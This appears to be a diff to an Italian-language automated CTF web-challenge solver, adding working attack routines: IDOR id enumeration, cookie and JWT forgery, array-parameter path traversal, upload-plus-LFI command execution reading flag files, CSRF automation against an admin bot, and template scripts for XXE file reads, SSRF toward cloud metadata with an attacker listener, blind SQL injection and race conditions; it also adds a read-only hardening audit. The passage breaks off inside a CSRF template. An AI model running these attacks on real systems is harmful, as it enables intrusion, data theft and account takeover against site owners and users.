     tried = set()
     for c in dict.fromkeys(cand):
         u = urllib.parse.urljoin(origin, c)
-        if u.rstrip("/") in seen or u in tried:
+        if u.rstrip("/") in seen or u in tried or _SKIP_LINK.search(u):
             continue
         tried.add(u)
         if len(tried) > 80:
@@ -1091,7 +1660,10 @@ def attack_time_cookie(start, got):
         if not re.fullmatch(r'\d{1,13}', v):
             continue
         orig = c.value
-        for nv in ("0", "1", "9999999999"):           # passato, poi futuro lontano
+        # 0/1/futuro (timestamp) + id bassi: cookie = id sessione prevedibile -> admin
+        # ponytail: fermo a 40; se l'id admin e' alto, usa ./solver req per allargare
+        lows = [str(i) for i in range(2, 41)] if re.fullmatch(r'\d{1,7}', v) else []
+        for nv in ("0", "1", "9999999999", *lows):
             if nv == orig:
                 continue
             c.value = nv
@@ -1146,6 +1718,14 @@ def attack_type_juggle(start, inv, got):
             u = bu + "?" + urllib.parse.urlencode({key: val})
             _, hh, bb, _ = http(u, note=f"nosql {key}={val}")
             _scan_resp(grab, bb, hh, f"nosql {key}")
+            if got:
+                return got
+        # parametro-ARRAY: ?k[]=..  (il backend lo tratta male -> errore che LEAKA,
+        # oppure passa un path). Classe array-param (es. ?richiesta[]=, ?id[]=../flag.txt).
+        for av in ("x", "../flag.txt", "../../../../flag.txt", "/flag.txt"):
+            u = bu + "?" + urllib.parse.urlencode({k + "[]": av})
+            _, hh, bb, _ = http(u, note=f"array-param {k}[]={av[:16]}")
+            _scan_resp(grab, bb, hh, f"array {k}[]")
             if got:
                 return got
     return got
@@ -1273,12 +1853,24 @@ def attack_upload(start, inv, got):
                 if got:
                     return got
                 continue
-            url = urllib.parse.urljoin(base, m.group(0).lstrip("/"))
-            _, _, sb, _ = http(url + "?c=" + urllib.parse.quote(
-                "cat /flag* flag* /flag.txt 2>/dev/null"), note="shell: cat /flag*")
+            rel = m.group(0).lstrip("/")
+            url = urllib.parse.urljoin(base, rel)
+            c = "?c=" + urllib.parse.quote("cat /flag* flag* /flag.txt 2>/dev/null")
+            _, _, sb, _ = http(url + c, note="shell: cat /flag*")
             grab(sb or "", "upload -> RCE")
             if got:
                 return got
+            # Shells' Revenge 2: la dir upload NON esegue PHP -> includi il file
+            # caricato via un parametro LFI (?page=uploads/.../s.php). Chain upload+LFI.
+            inc = c.replace("?", "&", 1)
+            for root in (base + "index.php", base):
+                for pn in ("page", "file", "include", "view", "path", "template",
+                           "doc", "load", "p", "req", "module"):
+                    u = root + "?" + urllib.parse.urlencode({pn: rel}) + inc
+                    _, _, ib, _ = http(u, note=f"include {pn}={rel}")
+                    grab(ib or "", f"upload -> include {pn}")
+                    if got:
+                        return got
     return got
 
 
@@ -1375,10 +1967,52 @@ def attack_ssti(start, inv, got):
     return got
 
 
+_IDOR_NOUNS = ("note", "notes", "user", "users", "item", "items", "post", "posts",
+               "order", "orders", "profile", "account", "file", "files", "doc", "docs",
+               "message", "messages", "msg", "product", "products", "card", "nft",
+               "comment", "comments", "ticket", "invoice", "report", "paste", "download")
+
+def attack_idor(start, pages, got):
+    """IDOR / enumerazione id su una risorsa: trova pattern '/<risorsa>/<numero>' nei
+    link e nel JS gia' visti e prova nomi di risorsa comuni (anche sotto /api/), poi
+    scorre gli id cercando i dati ALTRUI con la flag. Classe note/paste/profili per id
+    (es. una API /api/note/<id> enumerabile)."""
+    grab = _grab(got)
+    blob = "\n".join((b or "") for _, b in SEEN) + \
+           "\n" + "\n".join((p.get("body") or "") for p in (pages or []))
+    templates = set()
+    for pref, _n in re.findall(
+            r'((?:https?://[\w.:-]+)?(?:/[A-Za-z_][\w-]*)+/)(\d{1,7})(?![\w])', blob):
+        templates.add(urllib.parse.urljoin(start, pref) + "{}")
+    for pre in ("api/", "api/v1/", "", "rest/"):
+        for n in _IDOR_NOUNS:
+            templates.add(urllib.parse.urljoin(start, pre + n + "/") + "{}")
+    budget = [320]
+    for t in sorted(templates):
+        alive = 0
+        for i in range(0, 61):
+            if budget[0] <= 0:
+                return got
+            budget[0] -= 1
+            s, hh, bb, _ = http(t.format(i), note=f"idor {t.format('N')}")
+            if s and s < 400:
+                alive += 1
+                _scan_resp(grab, bb, hh, f"idor {t.format(i)}")
+                if got:
+                    return got
+            if i >= 4 and alive == 0:          # risorsa inesistente: non insisto
+                break
+    return got
+
+
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
     for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+                     ("IDOR / enumerazione id (/api/note/<id>, /user/<id>, ...)",
+                      lambda: attack_idor(start, pages, got)),
+                     ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
+                      lambda: attack_signed_cookie(start, got)),
                      ("cookie numerico/timestamp -> 0 (sblocco)",
                       lambda: attack_time_cookie(start, got)),
                      ("cookie base64/JSON (is_admin, prezzi)",
@@ -1441,6 +2075,10 @@ def _robots(base):
 
 def http(url, data=None, method=None, headers=None, timeout=15, note=None):
     """GET/POST mantenendo i cookie. Ritorna (status, headers, body, elapsed_s)."""
+    if LIVE:                                  # tetto richieste per pista (prima di sprecare rete)
+        if _LIVE_N[0] >= _LIVE_CAP:
+            raise _Budget()
+        _LIVE_N[0] += 1
     if isinstance(data, dict):
         data = urllib.parse.urlencode(data).encode()
     hdrs = {"User-Agent": "cysec"}
@@ -1469,10 +2107,18 @@ def http(url, data=None, method=None, headers=None, timeout=15, note=None):
     del SEEN[:-60]
     if FLAG_RE.search(bb or "") or FLAG_RE.search(str(hh)):
         HIT[-1] = True                       # questa richiesta ha restituito la flag
-    if LIVE:                                  # guidato: mostra la richiesta reale e l'esito
-        sig = next((f for f in FLAG_RE.findall(bb or "")), "")
-        print(f"      -> {m} {url}  [{st}] {len(bb or '')}b"
-              + (f"   <<< FLAG: {sig}" if sig else ""))
+    if LIVE:                                  # guidato: mostra SOLO cio' che e' interessante
+        path = urllib.parse.urlsplit(url).path or "/"
+        flag = next((f for f in FLAG_RE.findall(bb or "")), "")
+        loc = hh.get("Location", "") if isinstance(hh, dict) else ""
+        sig = (m, path, st, len(bb or ""))
+        if flag:                              # la flag: sempre
+            print(f"      -> [FLAG] {m} {path}   {flag}")
+        elif sig not in _LIVE_SEEN:           # risposta nuova (stato/dimensione mai visti): una volta
+            _LIVE_SEEN.add(sig)
+            if st != 404:                     # i 404 (path inesistenti) restano solo nel TRACE
+                print(f"      -> {m} {path}  [{st}] {len(bb or '')}b"
+                      + (f"  -> {urllib.parse.urlsplit(loc).path or loc}" if loc else ""))
     return st, hh, bb, time.time() - start
 
 
@@ -1510,8 +2156,31 @@ def b64d(s):
     return base64.b64decode(s + "=" * (-len(s) % 4))
 
 
+def _is_b64(s):
+    """True se s e' base64 di testo stampabile (es. un token = base64(username))."""
+    try:
+        return b64d(s).decode("utf-8").isprintable()
+    except Exception:
+        return False
+
+
 def ask(p):
     return input(p).strip()
+
+
+def _box(title, sub=""):
+    """Intestazione pulita e uniforme per le schermate del TUI (ASCII-safe)."""
+    print("\n" + "=" * 56)
+    print("  " + title)
+    if sub:
+        print("  " + sub)
+    print("=" * 56)
+
+
+def _hint(*msgs):
+    """Righe-suggerimento guidate, visibili in qualsiasi terminale (ASCII)."""
+    for m in msgs:
+        print("   suggerimento: " + m)
 
 
 def inject_points(url):
@@ -1806,6 +2475,7 @@ def t_cookie(url=None):
     url = url if url is not None else ask("URL: ")
     s, h, b, _ = http(url)
     print("Set-Cookie:", h.get("Set-Cookie", "(nessuno)"))
+    got = set()
     for c in _cj:
         print(f"- {c.name} = {c.value}")
         if re.match(r'^[\w-]+\.[\w-]+\.', c.value):
@@ -1815,6 +2485,13 @@ def t_cookie(url=None):
                 print("    base64 ->", b64d(c.value).decode("utf-8", "replace"))
             except Exception:
                 pass
+    # sessione firmata (Rack/Flask/Rails): cracca secret + forgia + replay
+    attack_signed_cookie(url, got)
+    attack_jwt(url, got)
+    for f in got:
+        print(f"\n  [+++] FLAG: {f}")
+    if got:
+        return
     if ask("Forgiare un cookie e rifare la richiesta? [s/N]: ").lower() == "s":
         name = ask("nome: ")
         val = ask("valore (es. true / admin / base64): ")
@@ -2183,6 +2860,17 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      "scarica i .js linkati e leggili: la password/flag e' spesso li'"],
             "chrome": chrome})
 
+    alts.append({"t": "IDOR / API: id enumerabili (/api/note/<id>, /user/<id>)",
+        "term": [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
+                 "| grep -aoE 'flag\\{{[^}}]*\\}}'",
+                 f"prova anche:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"],
+        "py": ["import urllib.request as U",
+               "for i in range(0, 80):",
+               f"    b = U.urlopen('{base}api/note/%d' % i).read().decode('utf-8','replace')",
+               "    if 'flag{' in b: print(b); break"],
+        "run": lambda got: attack_idor(start, pages, got),
+        "chrome": ["Network: guarda le chiamate /api/... e cambia l'id nell'URL"]})
+
     allck = [n for n, _ in inv["cookies"] if not _SESS_CK.match(n)] + list(inv["jsck"])
     if allck:
         n = allck[0]
@@ -2194,7 +2882,8 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             "py": ["import urllib.request as U",
                    f"r=U.urlopen(U.Request('{base}', headers={{'Cookie':'{n}=admin'}}))",
                    "print(r.read().decode())   # prova anche =0 (timestamp) o base64(JSON) is_admin=1"],
-            "run": lambda got: (attack_elevate(start, inv, got),
+            "run": lambda got: (attack_signed_cookie(start, got),
+                                attack_elevate(start, inv, got),
                                 attack_time_cookie(start, got),
                                 attack_json_cookie(start, got)),
             "chrome": ["Application -> Cookies: seleziona il sito",
@@ -2260,6 +2949,59 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                                          attack_tamper(start, inv, got),
                                          attack_upload(start, inv, got),
                                          attack_force_values(start, inv, pages, got))})
+
+    # Logica di business / gate (soldi, POW, URL visitato da un bot): generale per
+    # challenge "a logica" (bank/shop/voting) che l'automazione per-tecnica non risolve.
+    _txt = " ".join(_page_text(p["body"]) for p in (pages or [])) \
+        + " " + " ".join(b for _, b in SEEN)   # include le pagine viste da AUTENTICATO (pow/bot)
+    _money = [(f, n) for f in inv["forms"] for n, ty, _ in f["fields"]
+              if n and (_MONEY_RE.search(n) or ty == "number")]
+    _fields = [n for f in inv["forms"] for n, _, _ in f["fields"] if n]
+    _tok = _pow_token(_txt)
+    _has_pow = bool(_tok) or any(re.search(r'(?i)(pow|proof|nonce|hashcash)', n) for n in _fields)
+    _oob = _oob_signal(_txt) or any(re.search(r'(?i)(^url$|link|callback|website|^cv$)', n)
+                                    for n in _fields)
+    if _money or _has_pow or _oob:
+        steps = []
+        if _money:
+            act = _money[0][0]["action"]
+            steps += ["LOGICA IMPORTI (bank/shop/voting): il solver prova gia' negativo/zero/"
+                      "overflow e la race, e stampa la risposta del server per ognuno (sopra).",
+                      "  se blocca il negativo verso te stesso: registra un 2o conto e mandagli "
+                      "un importo NEGATIVO (spesso accredita il mittente).",
+                      f"  race / doppia spesa:   ./solver race '{act}'"]
+        if _has_pow:
+            steps += ["GATE PROOF-OF-WORK: da risolvere prima di inviare il form.",
+                      "  il solver riconosce lo schema sha256 e lo risolve dal vivo (vedi [AUTO])."]
+        if _oob:
+            _scheme = urllib.parse.urlsplit(start).scheme
+            steps += ["BOT/OOB: un bot (browser loggato, di solito admin) apre l'URL che gli dai.",
+                      "  Vuoi un'AZIONE del bot sulla challenge (CSRF): un furto-cookie via XSS",
+                      "  di solito non passa per via della CSP.",
+                      "  Il solver ha gia' fatto da solo: POW, pagina CSRF (bonifico bot->te) e invio URL.",
+                      f"  SCHEMA: la challenge e' {_scheme}:// -> servi la pagina sullo STESSO schema.",
+                      ("  Un tunnel https verso una challenge http e' BLOCCATO (mixed content):"
+                       if _scheme == "http" else "  https ok: nessun problema di mixed content."),
+                      "  Nel LAB usa il listener locale http (./solver oob da solo lo sceglie).",
+                      "  Poi ricontrolla il TUO saldo: se e' salito, la CSRF ha funzionato -> cerca",
+                      "  la flag nel tuo account. Forzare un URL tuo:  ./solver oob '" + start + "' <url>"]
+
+        def _gate_run(got, _m=_money, _p=_has_pow):
+            if _m:
+                _attack_logic(start, inv, got)
+            if not got and _p:
+                fpow, pf = _pow_field_of(inv)
+                urlf = fpow and any(n and _URL_RE.search(n) for n, _, _ in fpow["fields"])
+                if fpow and urlf:                     # OOB vero: automatizzo tutto dal vivo
+                    _oob_auto(start, fpow, pf, None, got)
+                elif fpow:                            # POW senza url: riconosco solo lo schema
+                    sch = _pow_scheme(fpow, pf)
+                    print(f"      [AUTO] POW schema = '{sch or '?'}'"
+                          + ("" if sch else " (non riconosciuto)"))
+            return got
+
+        alts.insert(0, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
+            "steps": steps, "term": [], "py": [], "chrome": [], "run": _gate_run})
 
     if inv["params"]:
         (bu, k), pv = next(iter(inv["params"].items()))
@@ -2340,9 +3082,27 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
 _CMD0 = ("curl", "./solver", "echo", "for", "grep", "python3", "base64", "mount", "find")
 
 
+def _short_cmd(cmd):
+    """Accorcia cookie/JWT lunghi nei comandi mostrati (l'intero resta in 't')."""
+    cmd = re.sub(r"(Cookie:\s*[\w.-]+=)[^'\" ]{20,}", r"\1…", cmd)
+    cmd = re.sub(r"(eyJ[\w-]{6})[\w-]{20,}", r"\1…", cmd)
+    return cmd
+
+
 def _print_alt(i, a):
     """Passi dell'alternativa scelta: Terminale e Chrome DevTools, pronti da incollare."""
     print(f"\n--- {i}) {a['t']} ---")
+    if a.get("steps"):
+        print("  RICETTA GUIDATA (passo-passo):")
+        k = 0
+        for s in a["steps"]:
+            if s.startswith("  "):
+                print(f"       {s.strip()}")
+            else:
+                k += 1
+                print(f"    {k}. {s}")
+        if not (a.get("term") or a.get("py") or a.get("chrome")):
+            return
     print("  TERMINALE (copia-incolla):")
     for s in a["term"]:
         pre = "$ " if (s.split() or [""])[0] in _CMD0 else "  "
@@ -2356,12 +3116,26 @@ def _print_alt(i, a):
         print(f"    > {s}")
 
 
-def t_auto(url=None):
+def t_auto(url=None, src=None):
     """Analizza l'URL per TIPOLOGIA: discovery -> inventario input -> attacchi per
-    tecnica. Output pulito: SOLO la flag se trovata, altrimenti il menu guidato."""
+    tecnica. Output pulito: SOLO la flag se trovata, altrimenti il menu guidato.
+    Se passi (o indichi) un allegato col sorgente, lo analizza PRIMA (white-box)."""
     url = url if url is not None else ask("URL del sito da attaccare: ")
     if not url:
         return
+    if src is None and sys.stdin.isatty():     # subito dopo l'URL: allegato opzionale
+        src = ask("Path allegato sorgente (zip/tar/dir, Invio per saltare): ")
+    if src:
+        src = os.path.expanduser(src.strip())
+        if os.path.exists(src):
+            print(f"\n[*] sorgente allegato: {src}  (analisi statica, no-IA)")
+            _src = _read_source(src)
+            if _src:
+                _print_source(_scan_source(_src), _src)
+            else:
+                print("  [-] allegato illeggibile/vuoto: proseguo black-box")
+        else:
+            print(f"  [-] allegato '{src}' inesistente: proseguo black-box")
     if not re.match(r'^https?://', url):
         url = "http://" + url
     _cj.clear()
@@ -2371,6 +3145,8 @@ def t_auto(url=None):
     TRACE.clear()                      # ogni analisi riparte pulita (comandi/script)
     WIN.clear()
     HIT.clear()
+    global _TARGET
+    _TARGET = url
     print(f"\n[*] analizzo {url} ...")
     pages, flags, frags = crawl(url)
     if not pages:
@@ -2438,8 +3214,8 @@ def _solved_menu():
 def _guided_menu(alts, mode):
     """Stampa il menu numerato pulito e gestisce il loop di azioni (comune a web e
     hardening): numero=passi, t=comandi fatti, s=salva script, e=edita, r=pagine."""
-    print("\nNessuna flag in automatico — scegli una pista: il tool PROVA da solo a"
-          "\narrivare alla flag e ti mostra ogni richiesta (scrivi il numero):\n")
+    _box("Nessuna flag in automatico — scegli una pista",
+         "il tool prova da solo (login incluso) e mostra solo le risposte utili")
     for i, a in enumerate(alts, 1):
         tag = "" if a.get("run") else "   (solo passi manuali)"
         print(f"  {i:>2}. {a['t']}{tag}")
@@ -2467,20 +3243,38 @@ def _guided_menu(alts, mode):
             print(" scelta non valida")
 
 
+def _ensure_session(start, got):
+    """Generico: se l'app e' dietro login e non siamo ancora dentro, registra+accede
+    (sessione nel jar condiviso) cosi' le prove della pista girano da AUTENTICATO,
+    invece di sbattere su 'please log in'. Usa i form username/password trovati."""
+    if AUTHED or not start:
+        return
+    inv = inventory(crawl(start)[0])
+    if any(ty == "password" for f in inv["forms"] for _, ty, _ in f["fields"]):
+        vprint("  [i] l'app ha un login: registro+accedo prima di provare la pista")
+        attack_login_flow(start, inv, got)
+
+
 def _guided_try(i, a):
-    """ESEGUE la pista scelta dal vivo contro il sito: mostra ogni richiesta reale e,
-    se funziona, stampa la flag. Se non basta, mostra i comandi veri tentati + i passi
-    manuali. E' questo che porta davvero alla flag, non il copia-incolla generico."""
+    """ESEGUE la pista scelta dal vivo contro il sito: si autentica se serve, mostra
+    SOLO le richieste interessanti e, se funziona, la flag. Se non basta, mostra pochi
+    comandi veri + i passi manuali. Tutte le richieste restano in 't' / salvabili con 's'."""
     global LIVE, VERBOSE
     if not a.get("run"):
         _print_alt(i, a)               # voce senza esecuzione: solo guida manuale
         return
-    print(f"\n--- {i}) {a['t']} — eseguo le prove (ogni riga '->' e' una richiesta reale) ---")
+    print(f"\n--- {i}) {a['t']} — provo dal vivo (mostro solo le risposte utili) ---")
     got = set()
     _SHOWN.clear()                     # cosi' la flag viene ristampata anche se gia' vista
+    _LIVE_SEEN.clear()
+    _LIVE_N[0] = 0
     n0, LIVE, VERBOSE = len(TRACE), True, True
     try:
-        a["run"](got)
+        _ensure_session(_TARGET, got)  # login automatico se l'app e' gated
+        if not got:
+            a["run"](got)
+    except _Budget:
+        print(f"      (fermato a {_LIVE_CAP} richieste per non intasare il sito; vedi tutto con 't')")
     except Exception as e:
         print(f"      (errore durante le prove: {e})")
     finally:
@@ -2492,11 +3286,13 @@ def _guided_try(i, a):
         print("  (salva lo script con 's' per la consegna)")
         return
     tried = TRACE[n0:]
-    print(f"\n  nessuna flag da questa pista ({len(tried)} richieste provate). "
-          "Comandi REALI tentati sul sito (copia-incolla, adattali a mano):")
-    for note, cmd in tried[-8:]:
-        print(f"    $ {cmd}")
-    print("  Se neanche a mano esce, apri i passi manuali qui sotto:")
+    print(f"\n  nessuna flag da questa pista ({_LIVE_N[0]} richieste; vedile tutte con 't', "
+          "salvale con 's').")
+    if tried and not a.get("steps"):     # sulla pista guidata (steps) il dump confonde: lo salto
+        print("  Ultimi comandi (cookie/token accorciati; interi con 't'):")
+        for note, cmd in tried[-3:]:
+            print(f"    $ {_short_cmd(cmd)}")
+    print("  Guida passo-passo:" if a.get("steps") else "  Se non basta, ecco i passi manuali:")
     _print_alt(i, a)
 
 
@@ -2938,21 +3734,31 @@ def _es_edit_menu(fn):
         elif c == "e":
             edit_script(fn)                       # apre $EDITOR/nano; salva ed esci per tornare
         elif c == "x":
+            if "<<<" in open(fn).read():
+                print("  [!] ci sono ancora <<<placeholder>>> da sostituire: edita (e) prima di eseguire.")
+                continue
+            ext = os.path.splitext(fn)[1]
+            interp = {".py": ["python3"], ".sh": ["bash"]}.get(ext)
+            if not interp:
+                print(f"  (questo file ({ext or 'senza estensione'}) non si esegue: aprilo col browser/a mano)")
+                continue
             print(f"\n--- eseguo ./{fn} (sul sistema) ---")
-            rc = subprocess.call(["bash", fn])    # lo script stampa [OK]/[KO] da se'
+            rc = subprocess.call(interp + [fn])   # lo script stampa [OK]/[KO] da se'
             print(f"--- fine (exit {rc}) ---")
         elif c == "n":
-            new = ask(" nuovo nome file (.sh) > ").strip()
+            new = ask(" nuovo nome file > ").strip()
             if not new:
                 continue
-            if not new.endswith(".sh"):
-                new += ".sh"
+            stem, ext = os.path.splitext(fn)
+            if not os.path.splitext(new)[1]:
+                new += ext or ".sh"
             shutil.copy(fn, new)
-            os.chmod(new, 0o755)
-            d = fn[:-3] + "_descrizione.txt"      # porta con se' anche la descrizione
+            if os.path.splitext(new)[1] in (".sh", ".py"):
+                os.chmod(new, 0o755)
+            d = stem + "_descrizione.txt"          # porta con se' anche la descrizione, se c'e'
             if os.path.exists(d):
-                shutil.copy(d, new[:-3] + "_descrizione.txt")
-            print(f" salvato -> ./{new} (+ descrizione)")
+                shutil.copy(d, os.path.splitext(new)[0] + "_descrizione.txt")
+            print(f" salvato -> ./{new}")
         else:
             print(" scelta non valida")
 
@@ -2966,6 +3772,60 @@ def _harden_show(sel):
             print(f"      # {desc}")
             if (f"hardening: {k} - {desc}", cmd) not in TRACE:
                 TRACE.append((f"hardening: {k} - {desc}", cmd))
+
+
+def harden_audit():
+    """Audit read-only della postura di sicurezza (stile linpeas/LinEnum/Lynis,
+    solo stdlib): SUID/SGID, world-writable, regole sudo, porte in ascolto,
+    gruppo docker, scadenza password, capabilities, cron, /var/log. NON modifica
+    nulla. Serve sia a risolvere i 'trova X' sia a verificare l'hardening fatto;
+    per il quadro completo lancialo da un utente con sudo."""
+    import subprocess
+    import os
+
+    def sh(c, timeout=90):
+        try:
+            return subprocess.run(["bash", "-c", c], capture_output=True,
+                                  text=True, timeout=timeout).stdout.strip()
+        except Exception as e:
+            return f"(errore: {e})"
+
+    checks = [
+        ("File SUID (privesc: incrocia con GTFOBins)",
+         "find / -xdev -type f -perm -4000 2>/dev/null | sort"),
+        ("File SGID",
+         "find / -xdev -type f -perm -2000 2>/dev/null | sort"),
+        ("World-writable in /home /etc /var /opt /srv (da correggere)",
+         "find /home /etc /var /opt /srv -xdev ! -type l -perm -0002 2>/dev/null | sort"),
+        ("Regole sudo dell'utente corrente",
+         "sudo -n -l 2>/dev/null"),
+        ("Contenuto di /etc/sudoers.d",
+         "sudo -n grep -rvhE '^#|^$' /etc/sudoers.d/ 2>/dev/null"),
+        ("Utenti con shell di login (uid>=1000)",
+         "awk -F: '$3>=1000 && $3<65000 && $7 ~ /sh$/{print $1\"  \"$7}' /etc/passwd"),
+        ("Scadenza password (uid>=1000)",
+         "for u in $(awk -F: '$3>=1000 && $3<65000{print $1}' /etc/passwd); do "
+         "printf '%-12s ' \"$u\"; sudo -n chage -l \"$u\" 2>/dev/null | "
+         "grep -iE 'Maximum|Password expires' | tr '\\n' ' '; echo; done"),
+        ("Porte in ascolto",
+         "ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null"),
+        ("Membri del gruppo docker (= root sull'host!)",
+         "getent group docker"),
+        ("Capabilities sui binari",
+         "command -v getcap >/dev/null && getcap -r / 2>/dev/null || echo '(getcap assente)'"),
+        ("Permessi /var/log",
+         "stat -c '%U:%G %a %n' /var/log 2>/dev/null"),
+        ("Cron di sistema + utente",
+         "ls -la /etc/crontab /etc/cron.d 2>/dev/null; crontab -l 2>/dev/null"),
+    ]
+    print("# AUDIT hardening (read-only) —", sh("hostname") or os.uname().nodename)
+    print("# nessuna modifica al sistema; per il quadro completo usa un utente sudo\n")
+    for title, cmd in checks:
+        out = sh(cmd)
+        print("=== " + title + " ===")
+        print(out if out else "(nulla / non disponibile)")
+        print()
+    print("[fine audit]")
 
 
 def t_harden(topic=None):
@@ -2987,16 +3847,21 @@ def t_harden(topic=None):
     WIN.clear()
     HIT.clear()
     while True:
-        print("\n=== HARDENING del sistema (Debian) ===")
+        _box("HARDENING del sistema (Debian)")
         for i, k in enumerate(keys, 1):
             print(f"  {i:>2}. {k}")
         print("   a. TUTTI gli argomenti")
         print("   g. GENERA lo script bash di consegna per un esercizio del prof")
-        c = ask("\n numero=mostra i comandi  |  a=tutti  |  g=genera script esercizio  |  "
+        print("   d. AUDIT read-only del sistema (SUID, sudo, porte, docker...)")
+        _hint("flusso tipico: d (vedi lo stato) -> g (genera lo script) -> adatta -> esegui.",
+              "l'esercizio non e' tra questi 18? torna al menu e scegli 3 (SCENARI) per lo scheletro.")
+        c = ask("\n numero=mostra i comandi  |  a=tutti  |  g=genera script  |  d=audit  |  "
                 "t=comandi finora  |  s=salva solve.sh  |  e=edita  |  0=indietro > ")
         if c in ("0", ""):
             break
-        if c == "g":
+        if c == "d":
+            harden_audit()
+        elif c == "g":
             _es_list()
             s = ask("\n numero esercizio (a=tutti, 0=annulla) > ")
             if s == "a":
@@ -3019,8 +3884,444 @@ def t_harden(topic=None):
             print(" scelta non valida")
 
 
+# ===========================================================================
+# SCENARI NON COPERTI dall'automazione: generano uno SCRIPT-BASE guidato
+# (con <<<placeholder>>> da sostituire e commenti '# >>>' che spiegano i passi).
+# Servono quando la tecnica non e' tra gli attacchi automatici: parti da qui,
+# adatti i placeholder e lanci/consegni. kind: web | hard ; ext: sh | py | html.
+# ===========================================================================
+SCENARI = [
+ ("generico_web", "Richiesta web su misura (replay/tamper)", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# Richiesta web su misura: adatta e lancia. Scegli UN caso, scommenta, adatta.
+U="<<<http://IP:PORTA/endpoint>>>"
+COOKIE="<<<name=value>>>"            # >>> cookie di sessione se serve, altrimenti lascia ""
+curl -s "$U?param=valore" -b "$COOKIE" | grep -oE 'flag\{[^}]+\}' || true
+# POST form:   curl -s "$U" -b "$COOKIE" --data-urlencode "campo=valore"
+# POST JSON:   curl -s "$U" -b "$COOKIE" -H 'Content-Type: application/json' --data '{"k":"v"}'
+# altro metodo/header: curl -s -X PUT "$U" -H 'X-Forwarded-For: 127.0.0.1' --data 'x=1'
+# >>> se e' dietro login: autentica prima e riusa lo stesso cookie.
+"""),
+
+ ("xxe", "XXE: leggi un file via entity XML esterna", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# XXE (XML External Entity): l'endpoint accetta XML -> leggi un file del server.
+U="<<<http://IP:PORTA/endpoint-xml>>>"
+FILE="<<</etc/passwd oppure /flag.txt>>>"
+curl -s "$U" -H 'Content-Type: application/xml' --data-binary @- <<XML | grep -oE 'flag\{[^}]+\}|root:.*' || true
+<?xml version="1.0"?>
+<!DOCTYPE r [ <!ENTITY x SYSTEM "file://$FILE"> ]>
+<r>&x;</r>
+XML
+# >>> per i sorgenti PHP usa: php://filter/convert.base64-encode/resource=index.php
+"""),
+
+ ("ssrf_oob", "SSRF out-of-band (il server fetcha un URL tuo)", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# SSRF: un parametro fa scaricare al SERVER un URL che gli dai tu.
+U="<<<http://IP:PORTA/fetch?url=FUZZ>>>"          # >>> lascia FUZZ dove va l'URL
+LISTENER="<<<http://TUO_IP:8000/>>>"              # >>> avvia: python3 -m http.server 8000
+for t in "$LISTENER" "http://127.0.0.1/" "http://localhost/" "file:///etc/passwd" "http://169.254.169.254/latest/meta-data/"; do
+  echo "== $t =="; curl -s "${U/FUZZ/$t}" | head -20
+done
+# >>> guarda la risposta e i log del listener: servizi interni, metadati, o la flag.
+"""),
+
+ ("graphql", "GraphQL: introspection + dump campi", "web", "sh", r"""#!/usr/bin/env bash
+set -euo pipefail
+# GraphQL: prima scopri lo schema, poi interroga i campi utili.
+U="<<<http://IP:PORTA/graphql>>>"
+echo "== introspection =="
+curl -s "$U" -H 'Content-Type: application/json' --data '{"query":"{__schema{types{name fields{name}}}}"}' | head -40
+echo; echo "== query mirata (adatta ai nomi trovati sopra) =="
+curl -s "$U" -H 'Content-Type: application/json' --data '{"query":"{ users { username password } }"}'
+# >>> cerca tipi tipo User/Flag/Secret e rifai la query con i loro campi.
+"""),
+
+ ("blind_sqli", "SQLi blind (boolean/time) char-by-char", "web", "py", r"""#!/usr/bin/env python3
+# SQLi BLIND: estrae un dato un carattere alla volta. Adatta URL, parametro, ORACOLO.
+import urllib.request, urllib.parse, string
+URL   = "<<<http://IP:PORTA/page>>>"
+PARAM = "<<<id>>>"
+SUB   = "(SELECT GROUP_CONCAT(flag) FROM flags)"   # >>> adatta tabella/colonna
+CHARS = string.printable.strip()
+
+def truthy(payload):
+    q = urllib.parse.urlencode({PARAM: payload})
+    body = urllib.request.urlopen(URL + "?" + q, timeout=10).read().decode("utf-8", "replace")
+    return "<<<testo presente solo se la condizione e' VERA>>>" in body   # >>> l'ORACOLO
+
+out = ""
+for i in range(1, 60):
+    for c in CHARS:
+        if truthy("1' AND SUBSTRING(%s,%d,1)='%s'-- -" % (SUB, i, c)):
+            out += c; print(out); break
+    else:
+        break
+print("RISULTATO:", out)
+# >>> variante TIME-BASED: metti SLEEP(2) nella condizione e misura time.time().
+"""),
+
+ ("race", "Race condition: N richieste in parallelo", "web", "py", r"""#!/usr/bin/env python3
+# RACE CONDITION: stessa azione ripetuta in parallelo (es. riscatta 2 volte un voucher).
+import urllib.request, threading
+URL  = "<<<http://IP:PORTA/endpoint>>>"
+DATA = b"<<<campo=valore>>>"       # >>> b"" per una GET
+def hit():
+    try:
+        r = urllib.request.urlopen(URL, data=DATA or None, timeout=10)
+        print(r.status, r.read()[:80])
+    except Exception as e:
+        print("err", e)
+ts = [threading.Thread(target=hit) for _ in range(30)]
+for t in ts: t.start()
+for t in ts: t.join()
+# >>> verifica se un'azione a uso singolo e' passata piu' volte (saldo, voto, codice).
+"""),
+
+ ("csrf_poc", "CSRF / OOB: un bot (admin) apre il tuo link", "web", "html", r"""<!-- CSRF/OOB: la challenge fa aprire questo file a un bot LOGGATO (di solito admin).
+  COSA FA: dal browser del bot invia un'azione sensibile (es. bonifico) verso di te.
+  PASSI MECCANICI (copia-incolla):
+    1) Sostituisci <<<...>>> qui sotto (URL challenge, il TUO utente).
+    2) Servilo in HTTP sul tuo IP:   python3 -m http.server 8000
+       ATTENZIONE: se la challenge e' http://, servi la pagina in http:// (NON un tunnel
+       https: il browser blocca il POST http da pagina https = "mixed content").
+    3) Fai login + POW + invio URL in un colpo:
